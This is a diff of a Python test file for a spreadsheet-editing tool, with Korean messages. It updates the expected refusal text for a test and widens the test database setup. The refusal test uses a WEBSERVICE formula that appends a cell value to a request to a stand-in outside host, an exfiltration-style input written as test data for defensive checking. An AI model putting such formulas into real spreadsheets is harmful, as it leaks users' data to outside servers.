@@ -126,7 +126,7 @@ async def test_a_formula_that_reaches_outside_the_file_is_refused_and_nothing_is
         {"op": "set_cells", "at": "A9", "values": [["안전"]]},
         {"op": "set_cells", "at": "B9", "values": [['=WEBSERVICE("http://x.test/"&A2)']]},
     ]}, ctx)
-    assert bad.failed and "쓸 수 없습니다" in bad.content
+    assert bad.failed and "사용할 수 없습니다" in bad.content
     async with local() as db:
         row = await office_doc.owned(db, artifact.id, user_id=USER, session_id=SESSION)
     assert row.version == 1
@@ -193,7 +193,8 @@ async def test_a_sheet_made_from_an_attached_csv_copies_it_as_written(local, mon
                 if isinstance(column.type, JSONB):
                     column.type, column.server_default = JSON(), None
         connection = await db.connection()
-        await connection.run_sync(metadata.create_all, tables=[metadata.tables["files"]])
+        await connection.run_sync(metadata.create_all, tables=[
+            metadata.tables[name] for name in ("files", "messages")])
         row = StoredFile(user_id=USER, session_id=SESSION, name="지점실적.csv", size=len(csv),
                          mime="text/csv", storage_key="k/지점실적.csv", text="", tokens=0)
         db.add(row)
